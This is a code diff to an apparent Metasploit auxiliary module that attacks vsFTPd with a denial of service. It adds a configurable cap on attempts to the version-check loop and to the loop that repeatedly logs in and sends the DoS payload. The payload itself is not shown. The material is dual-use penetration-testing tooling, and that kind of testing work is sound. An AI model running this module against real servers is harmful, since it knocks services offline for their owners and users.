@@ -38,6 +38,10 @@ class MetasploitModule < Msf::Auxiliary
         }
       )
     )
+
+    register_options([
+      OptInt.new('MAX_ATTEMPTS', [false, 'Maximum payload attempts before giving up (0 = unlimited)', 25])
+    ])
   end
 
   def check
@@ -57,10 +61,19 @@ class MetasploitModule < Msf::Auxiliary
     end
 
     s = ''
+    attempts = 0
+    max = datastore['MAX_ATTEMPTS'].to_i
     loop do
+      attempts += 1
+
       # get each line until our desired line shows or end line shows
       s = send_cmd(['STAT'], true)
       break if (s =~ /vsFTPd \d+\.\d+\.\d+/) || (s == "211 End of status\r\n")
+
+      if max > 0 && attempts > max
+        print_error("Reached #{max} attempts")
+        break
+      end
     end
     disconnect
 
@@ -89,8 +102,17 @@ class MetasploitModule < Msf::Auxiliary
 
     print_status('Sending DoS command')
 
+    attempts = 0
+    max = datastore['MAX_ATTEMPTS'].to_i
+
     loop do
-      print('.')
+      attempts += 1
+      if max > 0 && attempts > max
+        print_error("Reached #{max} attempts without DoS")
+        break
+      end
+      print_status("Attempt: #{attempts}")
+
       connect_login
       10.times do
         send_cmd([payload.to_s], false)
